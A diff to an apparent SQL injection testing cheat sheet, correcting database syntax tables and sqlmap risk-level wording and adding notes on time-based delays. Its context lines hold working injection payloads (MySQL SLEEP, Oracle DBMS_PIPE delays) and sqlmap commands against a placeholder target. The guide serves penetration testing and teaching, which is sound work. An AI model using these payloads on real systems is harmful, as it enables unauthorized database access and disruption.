@@ -38,7 +38,7 @@ Test every input: URL and body parameters, cookies, headers, and values inside J
 
 | Database | Version | Comment | Concatenation | Substring |
 | --- | --- | --- | --- | --- |
-| Oracle | `SELECT banner FROM v$version` | `--` | `'a'\|\|'b'` | `SUBSTR(s,1,1)` |
+| Oracle | `SELECT banner FROM v$version` | `--` or `/* */` | `'a'\|\|'b'` | `SUBSTR(s,1,1)` |
 | Microsoft | `SELECT @@version` | `--` or `/* */` | `'a'+'b'` | `SUBSTRING(s,1,1)` |
 | PostgreSQL | `SELECT version()` | `--` or `/* */` | `'a'\|\|'b'` | `SUBSTRING(s,1,1)` |
 | MySQL | `SELECT @@version` | `#`, `/* */` or `-- ` with a trailing space | `CONCAT('a','b')` | `SUBSTRING(s,1,1)` |
@@ -265,6 +265,8 @@ MySQL:       ' AND SLEEP(10)#
 Oracle:      '||dbms_pipe.receive_message(('a'),10)||'
 ```
 
+In MySQL, `AND` runs the delay only if a row matches the condition before it, and once per matching row. In Oracle, the database user needs permission to execute `DBMS_PIPE`.
+
 Conditional delay (PostgreSQL, stacked query):
 
 ```text
@@ -358,7 +360,7 @@ sqlmap -r request.txt -p id --dbms postgresql --technique T --time-sec 5
 sqlmap -r request.txt --second-url "https://TARGET/profile"
 ```
 
-Keep `--risk 1` on production: level 2 adds heavy time-based queries, and level 3 adds `OR` conditions that can modify many rows in an `UPDATE` or `DELETE`.
+Keep `--risk 1` on production: risk 2 adds heavy time-based queries, and risk 3 adds `OR` conditions that can modify many rows in an `UPDATE` or `DELETE`.
 
 ### From SQLi to files or commands
 
